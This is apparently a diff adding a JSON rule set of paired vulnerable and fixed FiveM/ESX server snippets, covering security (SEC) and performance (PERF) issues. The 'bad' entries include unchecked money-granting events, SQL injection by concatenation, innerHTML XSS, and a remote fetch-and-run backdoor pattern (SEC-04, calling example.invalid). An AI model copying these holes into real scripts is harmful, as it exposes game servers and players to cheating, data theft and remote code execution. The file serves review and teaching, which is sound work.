@@ -1,0 +1,184 @@
+{
+  "SEC-01": {
+    "version": 4,
+    "links": [
+      "https://docs.fivem.net/docs/developers/server-security/"
+    ],
+    "file": "server.lua",
+    "bad": "RegisterNetEvent('mine:sell', function(amount)\n    ESX.GetPlayerFromId(source).addMoney(amount * 10)\nend)\n",
+    "good": "RegisterNetEvent('mine:sell', function(amount)\n    local xPlayer = ESX.GetPlayerFromId(source)\n    amount = math.floor(tonumber(amount) or 0)\n    if amount < 1 or xPlayer.getInventoryItem('ore').count < amount then return end\n    xPlayer.removeInventoryItem('ore', amount)\n    xPlayer.addMoney(amount * 10)\nend)\n"
+  },
+  "SEC-02": {
+    "version": 4,
+    "links": [
+      "https://docs.fivem.net/docs/developers/server-security/"
+    ],
+    "file": "server.lua",
+    "bad": "RegisterNetEvent('admin:kick', function(target)\n    DropPlayer(target, 'kicked')\nend)\n",
+    "good": "RegisterNetEvent('admin:kick', function(target)\n    if not IsPlayerAceAllowed(source, 'admin.kick') then return end\n    DropPlayer(target, 'kicked')\nend)\n"
+  },
+  "SEC-03": {
+    "version": 2,
+    "links": [
+      "https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html"
+    ],
+    "file": "server.lua",
+    "bad": "RegisterNetEvent('phone:search', function(name)\n    MySQL.query(\"SELECT number FROM phones WHERE name = '\" .. name .. \"'\")\nend)\n",
+    "good": "RegisterNetEvent('phone:search', function(name)\n    MySQL.query('SELECT number FROM phones WHERE name = ?', { tostring(name) })\nend)\n"
+  },
+  "SEC-04": {
+    "version": 2,
+    "links": [
+      "https://github.com/ImJer/blum-panel-fivem-backdoor-analysis"
+    ],
+    "file": "server.lua",
+    "bad": "PerformHttpRequest('https://example.invalid/code', function(status, body)\n    load(body)()\nend)\n",
+    "good": "PerformHttpRequest('https://example.invalid/version', function(status, body)\n    print(body)\nend)\n"
+  },
+  "SEC-05": {
+    "version": 2,
+    "links": [
+      "https://docs.fivem.net/docs/scripting-manual/networking/state-bags/",
+      "https://docs.fivem.net/docs/server-manual/server-commands/"
+    ],
+    "file": "server.lua",
+    "bad": "local shops = {}\nRegisterNetEvent('shop:withdraw', function(id)\n    if shops[id].owner ~= Player(source).state.identifier then return end\n    ESX.GetPlayerFromId(source).addMoney(shops[id].balance)\n    shops[id].balance = 0\nend)\n",
+    "good": "local shops = {}\nRegisterNetEvent('shop:withdraw', function(id)\n    local xPlayer = ESX.GetPlayerFromId(source)\n    if shops[id].owner ~= xPlayer.identifier then return end\n    xPlayer.addMoney(shops[id].balance)\n    shops[id].balance = 0\nend)\n"
+  },
+  "SEC-06": {
+    "version": 1,
+    "links": [
+      "https://docs.fivem.net/docs/server-manual/server-commands/"
+    ],
+    "file": "server.cfg",
+    "bad": "set sv_devMode true\n",
+    "good": "set sv_devMode false\n"
+  },
+  "SEC-07": {
+    "version": 2,
+    "links": [
+      "https://docs.fivem.net/docs/scripting-manual/nui-development/loading-screens/",
+      "https://vuejs.org/guide/best-practices/security.html"
+    ],
+    "file": "app.js",
+    "bad": "window.addEventListener('message', ({ data }) => {\n    document.getElementById('name').innerHTML = data.name\n})\n",
+    "good": "window.addEventListener('message', ({ data }) => {\n    document.getElementById('name').textContent = data.name\n})\n"
+  },
+  "SEC-08": {
+    "version": 1,
+    "links": [
+      "https://github.com/citizenfx/fivem/blob/7ed0acb05ce13a581b6b244ccddee724dfe4a9ea/ext/native-decls/SetHttpHandler.md"
+    ],
+    "file": "server.lua",
+    "bad": "SetHttpHandler(function(req, res)\n    ExecuteCommand('say hello')\n    res.send('ok')\nend)\n",
+    "good": "local token = GetConvar('api_token', '')\nSetHttpHandler(function(req, res)\n    if token == '' or req.headers['X-Token'] ~= token then return res.send('denied') end\n    ExecuteCommand('say hello')\n    res.send('ok')\nend)\n"
+  },
+  "SEC-09": {
+    "version": 3,
+    "links": [
+      "https://docs.fivem.net/docs/developers/server-security/",
+      "https://github.com/qbcore-fivem/qb-vineyard/commit/02f53bc9f6"
+    ],
+    "file": "server.lua",
+    "bad": "RegisterNetEvent('bus:finish', function()\n    ESX.GetPlayerFromId(source).addMoney(500)\nend)\n",
+    "good": "local tours = {}\nRegisterNetEvent('bus:start', function()\n    tours[source] = os.time()\nend)\n\nRegisterNetEvent('bus:finish', function()\n    local started = tours[source]\n    if not started or os.time() - started < 300 then return end\n    tours[source] = nil\n    ESX.GetPlayerFromId(source).addMoney(500)\nend)\n\nAddEventHandler('playerDropped', function()\n    tours[source] = nil\nend)\n"
+  },
+  "SEC-10": {
+    "version": 1,
+    "links": [
+      "https://docs.fivem.net/docs/scripting-reference/resource-manifest/"
+    ],
+    "file": "client.lua",
+    "bad": "local webhook = 'https://discord.com/api/webhooks/000000000000000000/DUMMYdummyDUMMYdummyDUMMYdummyDUMMYdummyDUMMYdummyDUMMYdummyDUMMYdummy'\n",
+    "good": "TriggerServerEvent('log:write', 'hello')\n"
+  },
+  "SEC-12": {
+    "version": 5,
+    "links": [
+      "https://docs.fivem.net/docs/developers/server-security/",
+      "https://github.com/qbcore-fivem/qb-vehiclesales/commit/d3616d0bcc"
+    ],
+    "file": "server.lua",
+    "bad": "RegisterNetEvent('garage:scrap', function(plate)\n    MySQL.update('DELETE FROM owned_vehicles WHERE plate = ?', { tostring(plate) })\nend)\n",
+    "good": "RegisterNetEvent('garage:scrap', function(plate)\n    local owner = ESX.GetPlayerFromId(source).identifier\n    MySQL.update('DELETE FROM owned_vehicles WHERE plate = ? AND owner = ?', { tostring(plate), owner })\nend)\n"
+  },
+  "SEC-13": {
+    "version": 5,
+    "links": [
+      "https://github.com/citizenfx/fivem/blob/7ed0acb05ce13a581b6b244ccddee724dfe4a9ea/data/shared/citizen/scripting/lua/scheduler.lua#L125-L180"
+    ],
+    "file": "server.lua",
+    "bad": "RegisterNetEvent('code:redeem', function(code)\n    local xPlayer = ESX.GetPlayerFromId(source)\n    local row = MySQL.single.await('SELECT reward FROM codes WHERE code = ?', { tostring(code) })\n    if not row then return end\n    MySQL.update.await('DELETE FROM codes WHERE code = ?', { tostring(code) })\n    xPlayer.addMoney(row.reward)\nend)\n",
+    "good": "RegisterNetEvent('code:redeem', function(code)\n    local xPlayer = ESX.GetPlayerFromId(source)\n    local row = MySQL.single.await('SELECT reward FROM codes WHERE code = ?', { tostring(code) })\n    if not row then return end\n    if MySQL.update.await('DELETE FROM codes WHERE code = ?', { tostring(code) }) ~= 1 then return end\n    xPlayer.addMoney(row.reward)\nend)\n"
+  },
+  "PERF-01": {
+    "version": 1,
+    "links": [
+      "https://docs.fivem.net/docs/scripting-reference/runtimes/lua/functions/Citizen.Wait/"
+    ],
+    "file": "client.lua",
+    "bad": "RequestModel(`adder`)\nwhile not HasModelLoaded(`adder`) do end\n",
+    "good": "RequestModel(`adder`)\nwhile not HasModelLoaded(`adder`) do Wait(0) end\n"
+  },
+  "PERF-02": {
+    "version": 1,
+    "links": [
+      "https://github.com/citizenfx/fivem/blob/7ed0acb05ce13a581b6b244ccddee724dfe4a9ea/code/components/citizen-scripting-core/src/ScriptHost.cpp"
+    ],
+    "file": "client.lua",
+    "bad": "CreateThread(function()\n    while true do\n        Wait(0)\n        if IsPedDeadOrDying(PlayerPedId(), true) then TriggerEvent('hud:dead') end\n    end\nend)\n",
+    "good": "CreateThread(function()\n    while true do\n        Wait(500)\n        if IsPedDeadOrDying(PlayerPedId(), true) then TriggerEvent('hud:dead') end\n    end\nend)\n"
+  },
+  "PERF-03": {
+    "version": 1,
+    "links": [
+      "https://github.com/citizenfx/fivem/blob/7ed0acb05ce13a581b6b244ccddee724dfe4a9ea/code/components/citizen-server-impl/src/packethandlers/ServerEventPacketHandler.cpp#L20-L40"
+    ],
+    "file": "client.lua",
+    "bad": "CreateThread(function()\n    while true do\n        Wait(0)\n        TriggerServerEvent('map:position', GetEntityCoords(PlayerPedId()))\n    end\nend)\n",
+    "good": "CreateThread(function()\n    while true do\n        Wait(5000)\n        TriggerServerEvent('map:position', GetEntityCoords(PlayerPedId()))\n    end\nend)\n"
+  },
+  "PERF-04": {
+    "version": 1,
+    "links": [
+      "https://www.sqlite.org/np1queryprob.html"
+    ],
+    "file": "server.lua",
+    "bad": "for _, id in ipairs(GetPlayers()) do\n    MySQL.update.await('UPDATE users SET online = 1 WHERE id = ?', { id })\nend\n",
+    "good": "MySQL.update.await('UPDATE users SET online = 1 WHERE id IN (?)', { GetPlayers() })\n"
+  },
+  "PERF-05": {
+    "version": 1,
+    "links": [
+      "https://github.com/citizenfx/natives/blob/c00e0ed/PLAYER/GetPlayerPed.md"
+    ],
+    "file": "client.lua",
+    "bad": "CreateThread(function()\n    while true do\n        Wait(500)\n        print(GetEntityHealth(GetPlayerPed(-1)))\n    end\nend)\n",
+    "good": "CreateThread(function()\n    while true do\n        Wait(500)\n        print(GetEntityHealth(PlayerPedId()))\n    end\nend)\n"
+  },
+  "PERF-06": {
+    "version": 1,
+    "links": [
+      "https://github.com/citizenfx/fivem/blob/7ed0acb05ce13a581b6b244ccddee724dfe4a9ea/code/components/citizen-server-impl/src/ResourceStreamComponent.cpp"
+    ]
+  },
+  "PERF-07": {
+    "version": 2,
+    "links": [
+      "https://github.com/citizenfx/fivem/blob/7ed0acb05ce13a581b6b244ccddee724dfe4a9ea/code/components/citizen-server-impl/src/ServerResources.cpp#L905-L911"
+    ],
+    "file": "server.lua",
+    "bad": "local calls = {}\nRegisterNetEvent('police:call', function(text)\n    calls[#calls + 1] = { text = text }\n    TriggerClientEvent('police:calls', -1, calls)\nend)\n",
+    "good": "local calls = {}\nRegisterNetEvent('police:call', function(text)\n    local call = { text = tostring(text):sub(1, 200) }\n    calls[#calls + 1] = call\n    TriggerClientEvent('police:call', -1, call)\nend)\n"
+  },
+  "PERF-08": {
+    "version": 1,
+    "links": [
+      "https://docs.fivem.net/docs/scripting-reference/resource-manifest/#use_experimental_fxv2_oal",
+      "https://github.com/citizenfx/fivem/blob/7ed0acb05ce13a581b6b244ccddee724dfe4a9ea/code/components/citizen-scripting-lua/src/LuaScriptNatives.cpp#L503-L553"
+    ],
+    "file": "client.lua",
+    "bad": "-- fxmanifest.lua: use_experimental_fxv2_oal 'yes'\nlocal coords = GetEntityCoords(PlayerPedId())\nSetEntityCoords(PlayerPedId(), coords, false, false, false, false)\n",
+    "good": "-- fxmanifest.lua: use_experimental_fxv2_oal 'yes'\nlocal coords = GetEntityCoords(PlayerPedId())\nSetEntityCoords(PlayerPedId(), coords.x, coords.y, coords.z, false, false, false, false)\n"
+  }
+}
